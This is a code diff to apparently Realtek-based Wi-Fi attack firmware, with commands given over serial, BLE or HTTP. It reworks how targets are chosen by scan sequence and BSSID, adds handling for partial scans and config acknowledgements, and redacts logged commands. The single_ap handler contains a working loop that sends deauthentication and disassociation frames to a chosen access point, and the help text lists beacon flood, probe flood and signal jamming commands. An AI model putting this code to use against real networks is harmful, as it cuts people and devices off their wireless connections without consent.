@@ -301,12 +301,16 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
     spec.trim();
     if (spec.length() > 0) {
       String errMsg;
-      if (!applyTargetSpec(spec, false, errMsg)) {
+      if (applyTargetSpec(spec, source, false, false, true, errMsg, source == CTRL_CH_SERIAL) != TARGET_RESOLVE_OK) {
         return failCmd(errOut, errMsg, true);
       }
+    } else if (source != CTRL_CH_SERIAL) {
+      return failCmd(errOut, "Remote 'start deauther' requires '@<scan_seq> <BSSID,...|all>' or '@<scan_seq>'.", true);
     } else if (!hasSelectedTargetsSafe()) {
       // 决策 A：禁止无目标时默认全攻
       return failCmd(errOut, "No targets selected. Select targets or use 'start deauther all'.", true);
+    } else {
+      printTargetApsToSerial("DEAUTH");
     }
     stopConflictingModesBeforeAttack();
     if (!priorityStopPending) {
@@ -326,33 +330,42 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
       emergencyStopRequested = false;
     }
     stopConflictingModesBeforeAttack();
-    if (lockScanMutex()) {
-      target_aps.clear();
-      target_mode = false;
-      unlockScanMutex();
-    }
     cancelBleScanPush();
     scan_enabled = true;
     rtw_enter_critical(NULL, NULL);
     safetyStopState.markRfStarted(source);
     rtw_exit_critical(NULL, NULL);
+    ScanMetaSnapshot preMeta;
+    getScanMetaSnapshotSafe(preMeta);
     Serial.println("[INFO] Starting scan...");
-    bleSendLine("{\"t\":\"scan_begin\"}");
-    if (scanNetworks(false, false) == 0) {
+    blePushScanBegin(preMeta.scanSeq, false);
+    ScanOutcome outcome = scanNetworks(false, false);
+    scan_enabled = false;
+    refreshRfOwnerIfIdle();
+    if (scanOutcomeShouldCommitResults(outcome)) {
       printScanResults();
-      scan_enabled = false;
-      refreshRfOwnerIfIdle();
-      Serial.println("[INFO] Scan completed.");
+      if (outcome == SCAN_OUTCOME_PARTIAL) {
+        ScanMetaSnapshot postMeta;
+        getScanMetaSnapshotSafe(postMeta);
+        char warnMsg[112];
+        snprintf(warnMsg, sizeof(warnMsg),
+                 "[WARN] Partial scan completed (%u/%u batches); some channels may be missing.",
+                 (unsigned)postMeta.doneBatches, (unsigned)postMeta.totalBatches);
+        Serial.println(warnMsg);
+      } else {
+        Serial.println("[INFO] Scan completed.");
+      }
       return true;
-    }
-    else {
+    } else {
       cancelBleScanPush();
-      scan_enabled = false;
-      refreshRfOwnerIfIdle();
-      Serial.println("[ERROR] Scan failed.");
-      bleSendLine("{\"t\":\"scan_end\",\"n\":0,\"err\":1}");
-      bleSendLog("[ERROR] Wi-Fi scan failed.");
-      if (errOut) *errOut = "Wi-Fi scan failed.";
+      const char *reason = (outcome == SCAN_OUTCOME_CANCELLED)
+                             ? "Wi-Fi scan cancelled; previous scan results preserved."
+                             : ((outcome == SCAN_OUTCOME_TIMEOUT)
+                                  ? "Wi-Fi scan timed out; previous scan results preserved."
+                                  : "Wi-Fi scan failed; previous scan results preserved.");
+      Serial.print("[WARN] ");
+      Serial.println(reason);
+      if (errOut) *errOut = reason;
       return false;
     }
   }
@@ -363,7 +376,7 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
     else {
       Serial.println("[INFO] No scan results available. Try 'scan' first.");
     }
-    // 即使结果为空也向 BLE 推送 sync_begin/sync_end(n=0)，让重连后的 App 同步热点列表与已选目标
+    // 即使结果为空也向 BLE 推送 sync_begin/sync_end(n=0,seq=...)，让重连后的 App 同步热点列表与扫描代次
     blePushScanResults(true, true);
     return true;
   }
@@ -381,12 +394,16 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
     }
     if (spec.length() > 0) {
       String errMsg;
-      if (!applyTargetSpec(spec, false, errMsg)) {
+      if (applyTargetSpec(spec, source, false, false, true, errMsg, source == CTRL_CH_SERIAL) != TARGET_RESOLVE_OK) {
         return failCmd(errOut, errMsg, true);
       }
+    } else if (source != CTRL_CH_SERIAL) {
+      return failCmd(errOut, "Remote 'attack_time' requires '@<scan_seq> <BSSID,...|all>' or '@<scan_seq>'.", true);
     } else if (!hasSelectedTargetsSafe()) {
       // 决策 A：无目标时拒绝定时全攻
       return failCmd(errOut, "No targets selected. Select targets or use 'attack_time <ms> all'.", true);
+    } else {
+      printTargetApsToSerial("TIMED DEAUTH");
     }
     stopConflictingModesBeforeAttack();
     if (!priorityStopPending) {
@@ -406,7 +423,7 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
     spec.trim();
     if (spec.length() > 0) {
       String errMsg;
-      if (!applyTargetSpec(spec, false, errMsg)) {
+      if (applyTargetSpec(spec, source, false, false, true, errMsg, source == CTRL_CH_SERIAL) != TARGET_RESOLVE_OK) {
         return failCmd(errOut, errMsg, true);
       }
       stopConflictingModesBeforeAttack();
@@ -431,10 +448,14 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
       Serial.println("[INFO] Disassociation Attack stopped.");
       return true;
     } else {
+      if (source != CTRL_CH_SERIAL) {
+        return failCmd(errOut, "Remote 'disassoc' requires '@<scan_seq> <BSSID,...|all>' or '@<scan_seq>'.", true);
+      }
       if (!hasSelectedTargetsSafe()) {
         // 决策 A：未选目标禁止无参 disassoc 回退全攻
         return failCmd(errOut, "No targets selected. Select targets or use 'disassoc all'.", true);
       }
+      printTargetApsToSerial("DISASSOC");
       stopConflictingModesBeforeAttack();
       if (!priorityStopPending) {
         emergencyStopRequested = false;
@@ -649,63 +670,73 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
            startsWithIgnoreCase(command, "single ap ") ||
            command.equalsIgnoreCase("single_ap") ||
            command.equalsIgnoreCase("single ap")) {
-    std::vector<WiFiScanResult> snap = snapshotScanResults();
-    if (snap.empty()) {
-      return failCmd(errOut, "No scan results. Run 'scan' first.");
-    } else if (command.length() <= 10) {
-      return failCmd(errOut, "Missing AP index. Usage: single_ap <index>");
+    if (command.length() <= 10) {
+      return failCmd(errOut,
+                     (source == CTRL_CH_SERIAL)
+                       ? "Missing AP target. Usage: single_ap <index> or single_ap @<scan_seq> <BSSID>"
+                       : "Missing AP target. Usage: single_ap @<scan_seq> <BSSID>");
+    }
+    String targetSpec = command.substring(10);
+    targetSpec.trim();
+    WiFiScanResult targetAp;
+    size_t targetIdx = 0U;
+    String errMsg;
+    if (resolveSingleApTarget(targetSpec, source, targetAp, targetIdx, errMsg) != TARGET_RESOLVE_OK) {
+      return failCmd(errOut, errMsg, true);
+    }
+    char matchMsg[128];
+    snprintf(matchMsg, sizeof(matchMsg), "[SINGLE AP] Target #%lu SSID=\"%s\" BSSID=%s CH=%u",
+             (unsigned long)targetIdx,
+             targetAp.ssid[0] ? targetAp.ssid : "(hidden)",
+             targetAp.bssid_str,
+             (unsigned)targetAp.channel);
+    Serial.println(matchMsg);
+
+    stopConflictingModesBeforeAttack();
+    if (!priorityStopPending) {
+      emergencyStopRequested = false;
+    }
+    int targetCh = (int)targetAp.channel;
+    int prevCh = getCurrentChannelSafe();
+    if (wifi_set_channel(targetCh) != RTW_SUCCESS) {
+      Serial.print("[WARN] wifi_set_channel(");
+      Serial.print(targetCh);
+      Serial.println(") failed");
+      bleSendLog("[WARN] Switch CH " + String(targetCh) + " failed");
+      if (errOut) *errOut = "Failed to switch channel";
+      blePushStatus();
+      return false;
     } else {
-      String idxStr = command.substring(10);
-      idxStr.trim();
-      long idx = -1;
-      if (!parseStrictLong(idxStr, idx) || idx < 0 || idx >= (long)snap.size()) {
-        return failCmd(errOut, "Invalid single_ap index: " + idxStr);
-      } else {
-        stopConflictingModesBeforeAttack();
-        if (!priorityStopPending) {
-          emergencyStopRequested = false;
-        }
-        int targetCh = (int)snap[(size_t)idx].channel;
-        int prevCh = getCurrentChannelSafe();
-        if (wifi_set_channel(targetCh) != RTW_SUCCESS) {
-          Serial.print("[WARN] wifi_set_channel(");
-          Serial.print(targetCh);
-          Serial.println(") failed");
-          bleSendLog("[WARN] Switch CH " + String(targetCh) + " failed");
-          if (errOut) *errOut = "Failed to switch channel";
-          blePushStatus();
-          return false;
-        } else {
-          rtw_enter_critical(NULL, NULL);
-          safetyStopState.markRfStarted(source);
-          rtw_exit_critical(NULL, NULL);
-          setCurrentChannelSafe(targetCh);
-          refreshBleCoexOnBandSwitch(prevCh, targetCh);
-          for (unsigned long j = 0; j < num_send_frames; j++) {
-            if (shouldAbortCycle()) break;
-            if (targetCh >= 36 && j > 0 && (j % 32UL == 0UL) && isBleConnectedSafe()) {
-              serviceBleBreathingWindow(65UL, true);
-              if (shouldAbortCycle()) break;
-              if (wifi_set_channel(targetCh) == RTW_SUCCESS) {
-                setCurrentChannelSafe(targetCh);
-                refreshBleCoexOnBandSwitch(WIFI_CHANNEL, targetCh);
-              }
-            }
-            wifi_tx_deauth_frame(snap[(size_t)idx].bssid, dst_mac, deauth_reasons[j % num_deauth_reasons]);
-            wifi_tx_disassoc_frame(snap[(size_t)idx].bssid, dst_mac, disassoc_reasons[j % num_disassoc_reasons]);
-            delay(1);
+      rtw_enter_critical(NULL, NULL);
+      safetyStopState.markRfStarted(source);
+      rtw_exit_critical(NULL, NULL);
+      setCurrentChannelSafe(targetCh);
+      refreshBleCoexOnBandSwitch(prevCh, targetCh);
+      for (unsigned long j = 0; j < num_send_frames; j++) {
+        if (shouldAbortCycle()) break;
+        if (targetCh >= 36 && j > 0 && (j % 32UL == 0UL) && isBleConnectedSafe()) {
+          serviceBleBreathingWindow(65UL, true);
+          if (shouldAbortCycle()) break;
+          if (wifi_set_channel(targetCh) == RTW_SUCCESS) {
+            setCurrentChannelSafe(targetCh);
+            refreshBleCoexOnBandSwitch(WIFI_CHANNEL, targetCh);
           }
-          restoreDefaultChannelIfNeeded(false);
-          refreshRfOwnerIfIdle();
-          char msg[96];
-          snprintf(msg, sizeof(msg), "[SINGLE AP] Attacked %s on CH %u",
-                   snap[(size_t)idx].ssid, (unsigned)snap[(size_t)idx].channel);
-          Serial.println(msg);
-          bleSendLog(msg);
-          blePushStatus();
-          return true;
         }
+        wifi_tx_deauth_frame(targetAp.bssid, dst_mac, deauth_reasons[j % num_deauth_reasons]);
+        wifi_tx_disassoc_frame(targetAp.bssid, dst_mac, disassoc_reasons[j % num_disassoc_reasons]);
+        delay(1);
       }
+      restoreDefaultChannelIfNeeded(false);
+      refreshRfOwnerIfIdle();
+      char msg[128];
+      snprintf(msg, sizeof(msg), "[SINGLE AP] Attacked %s (%s) on CH %u",
+               targetAp.ssid[0] ? targetAp.ssid : "(hidden)",
+               targetAp.bssid_str,
+               (unsigned)targetAp.channel);
+      Serial.println(msg);
+      bleSendLog(msg);
+      blePushStatus();
+      return true;
     }
   }
   else if (command.equalsIgnoreCase("tx_stats")) {
@@ -841,19 +872,31 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
           key.equalsIgnoreCase("ap_pass") ||
           key.equalsIgnoreCase("admin_pass") ||
           key.equalsIgnoreCase("ble_name")) {
+        String keyLower = key;
+        keyLower.toLowerCase();
         if (!validateConfigSetting(key, rawValue, errMsg)) {
           blePushInfo();
+          blePushConfigAck(keyLower.c_str(), false, errMsg.c_str(), false);
           return failCmd(errOut, errMsg);
         } else {
           RuntimeConfigSnapshot prev;
           captureRuntimeConfig(prev);
           bool apChanged = false;
-          applyConfigSetting(key, rawValue, apChanged);
+          if (!applyConfigSetting(key, rawValue, apChanged)) {
+            restoreRuntimeConfig(prev);
+            secureZeroMemory(&prev, sizeof(prev));
+            blePushInfo();
+            blePushConfigAck(keyLower.c_str(), false, "Failed to apply config setting", false);
+            return failCmd(errOut, "Failed to apply config setting");
+          }
           FlashSaveResult saveRes = FLASH_SAVE_OK;
           if (!saveConfigToFlash(&saveRes)) {
             restoreRuntimeConfig(prev);
+            secureZeroMemory(&prev, sizeof(prev));
+            String flashErr = String("Flash persistence failed (") + flashSaveResultToStr(saveRes) + "); changes rolled back.";
             blePushInfo();
-            return failCmd(errOut, String("Flash persistence failed (") + flashSaveResultToStr(saveRes) + "); changes rolled back.");
+            blePushConfigAck(keyLower.c_str(), false, flashErr.c_str(), false);
+            return failCmd(errOut, flashErr);
           }
           if (strcmp(prev.ble_name, ble_name) != 0) {
             char nextBle[sizeof(ble_name)];
@@ -872,12 +915,16 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
             Serial.println("[CFG] Device provisioned & committed to Flash. Exited SAFE RECOVERY MODE.");
           }
           if (apChanged && isDeviceProvisioned() && apEnabled) scheduleApRestart();
+          bool apPendingNow = pendingApRestart;
+          secureZeroMemory(&prev, sizeof(prev));
           blePushInfo();
+          blePushConfigAck(keyLower.c_str(), true, nullptr, apPendingNow);
           return true;
         }
       }
       else if (key.equalsIgnoreCase("target")) {
-        if (!applyTargetSpec(rawValue, rawValue.length() == 0, errMsg)) {
+        TargetResolveStatus st = applyTargetSpec(rawValue, source, true, true, false, errMsg, source == CTRL_CH_SERIAL);
+        if (st != TARGET_RESOLVE_OK && st != TARGET_RESOLVE_CLEARED) {
           blePushStatus();
           return failCmd(errOut, errMsg);
         }
@@ -890,11 +937,13 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
     }
     else if (setting.equalsIgnoreCase("target")) {
       String errMsg;
-      applyTargetSpec("", true, errMsg);
+      applyTargetSpec("", source, true, false, false, errMsg, false);
       blePushStatus();
       return true;
     } else {
-      return failCmd(errOut, "Invalid set syntax: " + setting);
+      char safeSet[128];
+      redactSensitiveCommandCstr(command.c_str(), safeSet, sizeof(safeSet));
+      return failCmd(errOut, String("Invalid set syntax: ") + safeSet);
     }
   }
   else if (command.equalsIgnoreCase("reset_config")) {
@@ -919,8 +968,11 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
     FlashSaveResult saveRes = FLASH_SAVE_OK;
     if (!saveConfigToFlash(&saveRes)) {
       restoreRuntimeConfig(prev);
+      secureZeroMemory(&prev, sizeof(prev));
+      String resetErr = String("Factory reset failed: Flash ") + flashSaveResultToStr(saveRes) + "; changes rolled back.";
       blePushInfo();
-      return failCmd(errOut, String("Factory reset failed: Flash ") + flashSaveResultToStr(saveRes) + "; changes rolled back.");
+      blePushConfigAck("reset_config", false, resetErr.c_str(), false);
+      return failCmd(errOut, resetErr);
     }
     invalidateHttpAuthSession();
     if (strcmp(prev.ble_name, ble_name) != 0) {
@@ -929,6 +981,7 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
       boundedStrCopy(ble_name, sizeof(ble_name), prev.ble_name);
       updateBleName(nextBle);
     }
+    secureZeroMemory(&prev, sizeof(prev));
 
     stopAllActiveAttacks();
     haltPromiscSniff();
@@ -942,6 +995,7 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
       enterStaMode("reset_config");
     }
     blePushInfo();
+    blePushConfigAck("reset_config", true, nullptr, false);
     blePushStatus(true);
     Serial.println("[CFG] Factory reset committed to Flash -> SAFE UNPROVISIONED MODE (SoftAP & RF disabled).");
     Serial.println("[CFG] Set a custom password to reactivate: set ap_pass <8..63 chars>");
@@ -967,18 +1021,21 @@ bool executeCommand(String command, String *errOut, bool fromHttp, ControlChanne
   }
   else if (command.equalsIgnoreCase("help")) {
     Serial.println("Scan & Info: scan, results, info, help, tx_stats, reset_txstats");
-    Serial.println("Attack: start deauther [<i,j|all>], disassoc [<i,j|all>], single_ap <index>, random_attack, attack_time <ms> [<i,j|all>], stop [all|deauther], unlock [<epoch>]");
+    Serial.println("Attack (BLE/HTTP): start deauther @<seq> <BSSID,...|all>, disassoc @<seq> <BSSID,...|all>, single_ap @<seq> <BSSID>, attack_time <ms> @<seq> <BSSID,...|all>");
+    Serial.println("Attack (UART shortcuts): start deauther [<i,j|all>], disassoc [<i,j|all>], single_ap <index>, random_attack, stop [all|deauther], unlock [<epoch>]");
     Serial.println("Flood & Jam: beacon_flood, probe_flood, signal_jam, deauth_sniff");
     Serial.println("Sniffer: start sniff, sniff beacon/probe/deauth/eapol/pwnagotchi/all, sniff_time <ms> [mode], stop sniff, hop on/off, set ch <c>, clear_logs");
     Serial.println("Security & Config: pair [off], unpair, set ap_ssid/ap_pass/admin_pass/ble_name/cycle_delay/scan_time/num_frames/start_channel/scan_cycles/led/target <val>, reset_config, ap on/off");
     Serial.println("Web: connect to WiFi '" + String(ap_ssid) + "' and open 192.168.1.1 in browser");
     bleSendLog("Cmds: scan | results | info | help | pair [off] | unpair | tx_stats | reset_txstats | ap on/off | stop | unlock <epoch>");
-    bleSendLog("Atk: start deauther/disassoc <i,j|all> | single_ap <index> | random_attack | attack_time <ms> <spec> | beacon_flood | probe_flood | signal_jam | deauth_sniff");
+    bleSendLog("Atk: start deauther/disassoc @<seq> <BSSID,...|all> | single_ap @<seq> <BSSID> | attack_time <ms> @<seq> <spec> | random_attack");
     bleSendLog("Sniff/Cfg: start sniff | sniff <mode> | sniff_time <ms> [mode] | stop sniff | hop on/off | set ch <c> | clear_logs | set <k> <v> | reset_config");
     return true;
   }
   else {
-    return failCmd(errOut, "Unknown command: " + command);
+    char safeCmd[128];
+    redactSensitiveCommandCstr(command.c_str(), safeCmd, sizeof(safeCmd));
+    return failCmd(errOut, String("Unknown command: ") + safeCmd);
   }
 }
 
